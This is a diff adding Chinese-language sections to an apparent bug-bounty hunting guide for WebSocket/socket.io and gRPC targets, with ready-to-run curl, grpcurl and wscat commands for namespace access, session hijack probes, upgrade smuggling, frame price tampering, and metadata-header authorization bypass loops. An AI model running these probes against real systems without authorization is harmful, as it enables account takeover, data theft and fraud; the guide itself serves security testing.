@@ -143,6 +143,95 @@ python3 -c "import struct,sys;m=b'';sys.stdout.buffer.write(b'\x00'+struct.pack(
 curl -sS -X POST "https://<TARGET>/<pkg>.Service/<Method>" -H 'Content-Type: application/grpc-web+proto' --binary-data @req.bin | xxd | head -20
 ```
 
+### 补充：hunt-websocket 的可执行细节
+
+**socket.io 的 namespace 是协议包，不是 URL 参数**（本卡 §3.4 只到 sid，没讲 namespace）
+
+```text
+40/admin,                     ← 4=Engine.IO MESSAGE, 0=socket.io CONNECT, /admin, = namespace
+40/admin,{"sid":"..."}        ← 服务端接受（低权能进 /admin 就是洞）
+44/admin,{"message":"..."}    ← 服务端拒绝
+42/admin,["join",{"room":"user_999_private"}]   ← 进 namespace 后发 EVENT 加入房间
+```
+
+- `?EIO=4&transport=websocket&nsp=/admin` 这种写法**会被静默忽略**，你连的其实是 root namespace——「以为测了 /admin」是最常见假阴性。
+- 判据要区分「连上 namespace（`40` ack）」与「收到 `42` 事件帧里的他人数据」；只有后者算成立，空 namespace 的 40 什么都不证明。
+
+**`sid` 伪造探测（会话固定/劫持面）**
+
+```bash
+curl -s "https://<TARGET>/socket.io/?EIO=4&transport=polling&sid=<FAKE_OR_VICTIM_SID>"
+# 400 "Session ID unknown" = 正常；200 且恢复出别人的流 = bug
+```
+
+**握手层的 Upgrade smuggling（注意：不是帧走私）**——WS 建立后所有内容是 WS 帧，代理不会再当 HTTP 解析，所以往 wscat 里粘 `GET /admin HTTP/1.1` 毫无作用；要看的是**握手之前**：
+
+- A：`Sec-WebSocket-Version: 777`（源站应回 `426`），看代理是否仍然隧道转发；
+- B：`Upgrade: websocket` 配 `Connection: keep-alive`（不一致），看谁按谁的语义处理；
+- C：101「成功」后在同一连接上夹带第二个请求体，再发正常请求看是否 desync。
+
+手工只做单个变量对照，成套用例用 Burp 的 **HTTP Request Smuggler**（自带 WS-upgrade 测试）；判定同经典走私：时间/差分探针 + 真实影响 + OAST 收到回调，单次可疑响应不算。
+
+**帧级篡改（金融/游戏面）**：在 Burp WebSockets history 里改 `{"price":100}`→`{"price":0.01}`、`{"amount":1}`→`{"amount":9999}`、`{"userId":123}`→`{"userId":1}`，**必须回到 REST/订单接口或新开一条 socket 确认服务端真落了**——UI 把你的帧乐观回显回来是回声，不是证据。无 per-message auth 同理：无 Cookie 发 `{"type":"getUserData","userId":1}`、低权发 `deleteUser`，要有可验证副作用（删掉测试用户、返回 secret config），「被接受但静默丢弃」不算。
+
+**工具与取证**：`npm i -g wscat`、`brew install websocat`（`-n1` 发一帧就退）；帧历史用 Burp MCP `get_proxy_websocket_history` 枚举，CSWSH/走私的出网证明用 Collaborator（`generate_collaborator_payload` → `get_collaborator_interactions`）。
+
+### 补充：hunt-grpc 的可执行细节
+
+**指纹（两发就能定，别急着上 grpcurl）**
+
+```bash
+echo | openssl s_client -alpn h2 -connect <TARGET>:443 2>/dev/null | grep -i "ALPN.*h2"
+curl -s --http2-prior-knowledge -X POST "http://<TARGET>:9090/x.Y/Z" -H 'content-type: application/grpc' -o /dev/null -D - | grep -i grpc-status
+curl -s --http2 -X POST "https://<TARGET>/grpc.health.v1.Health/Check" -H 'content-type: application/grpc-web+proto' -o /dev/null -D - | grep -i 'grpc-status\|content-type'
+```
+
+任意乱路径也回 `grpc-status: 12 (UNIMPLEMENTED)` ⇒ 该端口后面是 gRPC（或 gateway/Envoy），但**只是传输证据**，不是洞。
+
+**反射目录要按关键词筛，不要整份读完**
+
+```bash
+for SVC in $(grpcurl -plaintext <TARGET>:50051 list); do echo "== $SVC =="; grpcurl -plaintext <TARGET>:50051 list "$SVC"; done | tee grpc-catalog.txt
+grep -iE 'admin|internal|debug|secret|impersonate|exec|migrate|reset|delete' grpc-catalog.txt
+grpcurl -plaintext <TARGET>:50051 describe .admin.DeleteUserRequest      # 拿消息字段名再编 payload
+```
+
+**皇冠：edge 认证 + 后端信任代理注入的 metadata（必须两边都测）**
+
+```bash
+for H in "x-user-id: 1" "x-authenticated-user: admin" "x-tenant-id: 0" "x-internal-request: true" \
+         "x-forwarded-for: 127.0.0.1" "x-envoy-internal: true" "grpc-internal-encoding-request: true"; do
+  echo "== $H =="; grpcurl -plaintext <TARGET>:50051 -H "$H" -d '{}' internal.InternalService/GetSecrets 2>&1 | head -3
+done
+# -bin 元数据走私：中间件常只查文本 metadata
+grpcurl -plaintext <TARGET>:50051 -H "auth-token-bin: $(printf admin|base64)" -d '{}' admin.AdminService/GetConfig
+```
+
+只在自己绕过端口上打通不算数——**要证明公共代理会把你注入的 `x-user-id` 原样转给后端**，那才是真实可达的越权。
+
+**反射关着也能打（三条路）**
+
+```bash
+# ① 描述符泄露
+for P in proto api/proto swagger.json openapiv2 service.swagger.json descriptor.pb; do
+  printf '%-24s ' "$P"; curl -s -o /dev/null -w '%{http_code}\n' "https://<TARGET>/$P"; done
+# ② 源码/registry 泄露 → 重建描述符集
+gh search code --owner "<ORG>" 'service ' filename:.proto --limit 20
+protoc --descriptor_set_out=bundle.bin --include_imports -I proto/ proto/*.proto
+grpcurl -protoset bundle.bin -plaintext <TARGET>:50051 list
+# ③ 转码面直接打 JSON（grpc-gateway / Envoy / Connect）
+curl -s -X POST "https://<TARGET>/v1/admin/users:list" -H 'content-type: application/json' -d '{}'
+curl -s -X POST "https://<TARGET>/admin.AdminService/ListUsers" -H 'content-type: application/json' -d '{}'
+curl -s "https://<TARGET>/user.UserService/GetUser" -H 'content-type: application/grpc-web+json' -H 'x-grpc-web: 1' -d '{"user_id":1}'
+curl -s "https://<TARGET>/user.UserService/GetUser" -H 'content-type: application/json' -H 'connect-protocol-version: 1' -d '{"user_id":1}'
+```
+
+二进制帧要真构造（别手糊）：`protoscope -s <<<'1: 1' > msg.bin` → 帧 = `00`(未压缩) + 4 字节大端长度 + protobuf，再 `--data-binary @frame.bin`。转码路由常与内部 gRPC 面共用同一后端——一旦它暴露 `AdminService` 或省掉了客户端本该带的鉴权，就是**外部可达**的越权。
+
+**判据与假阳性**：`grpc-status: 0` 且有敏感数据 = 命中；`16 Unauthenticated` / `7 PermissionDenied` = 鉴权在生效，直接关掉这条候选；反射开着但方法全要票 = 只是设计选择，不报；内网明文 gRPC（无 TLS）只在公网可达时才算。
+
+**Rapid Reset（CVE-2023-44487）别用压测工具证**：`h2load`/`ghz` 是吞吐基准器，没有 HEADERS + 立即 RST_STREAM 的交错模式，证不了；优先**版本匹配**——`curl -sI --http2 https://<TARGET>/ | grep -i '^server:'`，已缓解版本：nghttp2 ≥ 1.57.0、Envoy ≥ 1.27.1/1.26.5/1.25.10/1.24.11、grpc-go ≥ 1.56.3/1.57.1/1.58.3、含 2023-10 修复的 Go net/http。
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给谁 |
